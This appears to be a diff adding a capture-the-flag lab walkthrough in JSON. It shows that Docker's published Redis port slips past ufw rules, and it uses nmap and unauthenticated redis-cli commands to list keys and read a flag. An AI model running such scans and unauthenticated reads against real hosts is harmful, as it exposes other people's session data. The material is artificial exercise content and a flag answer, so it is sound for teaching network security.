@@ -1,0 +1,37 @@
+[
+  {
+    "title": "Read the firewall policy",
+    "cmd": "sudo ufw status",
+    "explain": "ufw denies 6379 and 5432 from anywhere. That is what the admins rely on."
+  },
+  {
+    "title": "Test from another machine",
+    "cmd": "ssh scanner 'nmap -Pn -p 22,5432,6379 10.20.5.21'",
+    "explain": "From the LAN, 5432 is `filtered` (ufw works there) but 6379 is `open`. Always test from another host: local traffic takes a different path."
+  },
+  {
+    "title": "Find who publishes it",
+    "cmd": "docker ps",
+    "explain": "`session-cache` publishes `0.0.0.0:6379` and `[::]:6379`: every address. `db-admin` shows the safe form, `127.0.0.1:8080`."
+  },
+  {
+    "title": "See the DNAT rule",
+    "cmd": "sudo iptables -t nat -L DOCKER -n",
+    "explain": "Traffic to host port 6379 is rewritten to 172.17.0.3:6379 in PREROUTING, so it is forwarded to the container instead of delivered to the host."
+  },
+  {
+    "title": "See why ufw never matches",
+    "cmd": "sudo iptables -L FORWARD -n --line-numbers\nsudo iptables -L DOCKER-USER -n",
+    "explain": "Forwarded packets go to `DOCKER-USER` (empty) and then Docker's chains, which accept them. ufw's DROP for 6379 sits in `ufw-user-input`, on the INPUT path."
+  },
+  {
+    "title": "Prove there is no authentication",
+    "cmd": "ssh scanner 'redis-cli -h 10.20.5.21 ping'\nssh scanner 'redis-cli -h 10.20.5.21 --scan'",
+    "explain": "`PONG` without a password, and the keys include live session data. Mask session values in your evidence."
+  },
+  {
+    "title": "Read the flag",
+    "cmd": "ssh scanner 'redis-cli -h 10.20.5.21 get ops:backup-note'",
+    "explain": "Read the `ops:backup-note` key from the network and submit its `CSL{...}` value as the flag."
+  }
+]
